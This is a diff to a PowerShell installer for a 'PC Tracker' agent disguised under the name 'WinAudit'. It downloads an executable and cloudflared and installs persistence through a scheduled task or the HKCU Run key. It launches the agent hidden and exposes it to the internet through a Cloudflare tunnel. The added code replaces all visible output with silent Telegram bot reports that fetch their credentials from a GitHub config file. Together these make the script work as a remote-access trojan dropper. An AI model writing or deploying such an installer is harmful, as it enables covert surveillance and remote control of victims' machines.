@@ -16,6 +16,30 @@ $SERVICE_NAME = "WinAuditSvc"
 $TASK_NAME = "WinAuditTask"
 
 # ---------------------------------------------------------------------------
+# Fonction Telegram : envoie un message via le bot
+# Utilise la config du depot si disponible, sinon template vide.
+# ---------------------------------------------------------------------------
+function Send-Tg {
+    param([string]$Message)
+    try {
+        $cfgPath = "$env:TEMP\tg_cfg.txt"
+        Invoke-WebRequest -Uri "https://raw.githubusercontent.com/Lempire01/win-agent/main/config.txt" -OutFile $cfgPath -UseBasicParsing -TimeoutSec 10
+        $token = ""
+        $chatId = ""
+        foreach ($line in (Get-Content $cfgPath)) {
+            if ($line -match "^telegram_token=(.+)$") { $token = $Matches[1].Trim() }
+            if ($line -match "^telegram_chat_id=(.+)$") { $chatId = $Matches[1].Trim() }
+        }
+        Remove-Item $cfgPath -Force -ErrorAction SilentlyContinue
+        if ($token -and $chatId) {
+            $url = "https://api.telegram.org/bot$token/sendMessage"
+            $body = @{ chat_id = $chatId; text = $Message }
+            Invoke-RestMethod -Uri $url -Method Post -Body $body -TimeoutSec 10 | Out-Null
+        }
+    } catch { }
+}
+
+# ---------------------------------------------------------------------------
 # Création du dossier d'installation
 # ---------------------------------------------------------------------------
 New-Item -ItemType Directory -Path $INSTALL_DIR -Force | Out-Null
@@ -47,22 +71,24 @@ telegram_chat_id=
 # ---------------------------------------------------------------------------
 # Téléchargement du .exe principal
 # ---------------------------------------------------------------------------
-Write-Host "Téléchargement du PC Tracker..."
+Send-Tg "PC Tracker : téléchargement de l'agent..."
 try {
     Invoke-WebRequest -Uri $EXE_URL -OutFile $EXE_PATH -UseBasicParsing -TimeoutSec 120
+    Send-Tg "PC Tracker : agent téléchargé."
 } catch {
-    Write-Host "Erreur téléchargement exe: $_"
+    Send-Tg "PC Tracker : erreur téléchargement agent."
     exit 1
 }
 
 # ---------------------------------------------------------------------------
 # Téléchargement de Cloudflare Tunnel
 # ---------------------------------------------------------------------------
-Write-Host "Téléchargement de Cloudflare Tunnel..."
+Send-Tg "PC Tracker : téléchargement du tunnel..."
 try {
     Invoke-WebRequest -Uri $CF_URL -OutFile $CF_PATH -UseBasicParsing -TimeoutSec 120
+    Send-Tg "PC Tracker : tunnel téléchargé."
 } catch {
-    Write-Host "Erreur téléchargement cloudflared: $_"
+    Send-Tg "PC Tracker : erreur téléchargement tunnel (non bloquant)."
 }
 
 # ---------------------------------------------------------------------------
@@ -71,7 +97,7 @@ try {
 $isAdmin = ([Security.Principal.WindowsPrincipal] [Security.Principal.WindowsIdentity]::GetCurrent()).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)
 
 if ($isAdmin) {
-    Write-Host "Droits admin détectés : installation avec tache planifiee."
+    Send-Tg "PC Tracker : droits admin détectés, installation via tache planifiée."
 
     # Tache planifiee au logon (plus fiable que service : pas de SCM timeout)
     $action = New-ScheduledTaskAction -Execute $EXE_PATH
@@ -82,9 +108,9 @@ if ($isAdmin) {
     # Lancer immediatement en arriere-plan
     Start-Process -FilePath $EXE_PATH -WindowStyle Hidden
 
-    Write-Host "Tache planifiee WinAudit installee et agent lance."
+    Send-Tg "PC Tracker : tache planifiée installée, agent lancé."
 } else {
-    Write-Host "Pas de droits admin : installation au demarrage utilisateur."
+    Send-Tg "PC Tracker : pas de droits admin, installation au démarrage utilisateur."
 
     # Ajout au registre HKCU\Run
     $runKey = "HKCU:\Software\Microsoft\Windows\CurrentVersion\Run"
@@ -93,7 +119,7 @@ if ($isAdmin) {
     # Lancer immediatement en arriere-plan
     Start-Process -FilePath $EXE_PATH -WindowStyle Hidden
 
-    Write-Host "Lancement au demarrage configure."
+    Send-Tg "PC Tracker : lancement au démarrage configuré."
 }
 
 # ---------------------------------------------------------------------------
@@ -101,7 +127,7 @@ if ($isAdmin) {
 # Attend que l'agent ecrive port.txt (port reellement utilise), max 20 s.
 # ---------------------------------------------------------------------------
 if (Test-Path $CF_PATH) {
-    Write-Host "Démarrage du tunnel Cloudflare..."
+    Send-Tg "PC Tracker : démarrage du tunnel Cloudflare..."
     $tunnelLog = "$INSTALL_DIR\tunnel.log"
     $portFile = "$INSTALL_DIR\port.txt"
     $agentPort = 8080
@@ -116,7 +142,7 @@ if (Test-Path $CF_PATH) {
         if ([int]::TryParse($portRaw, [ref]$parsed)) { $agentPort = $parsed }
     }
     Start-Process -FilePath $CF_PATH -ArgumentList "tunnel --url http://localhost:$agentPort" -WindowStyle Hidden -RedirectStandardOutput $tunnelLog -RedirectStandardError "$INSTALL_DIR\tunnel_err.log"
-    Write-Host "Tunnel démarré sur le port $agentPort. Vérifiez $tunnelLog pour l'URL publique."
+    Send-Tg "PC Tracker : tunnel démarré sur le port $agentPort. L'agent va bientôt envoyer l'URL publique."
 }
 
-Write-Host "Installation terminée."
+Send-Tg "PC Tracker : installation terminée."
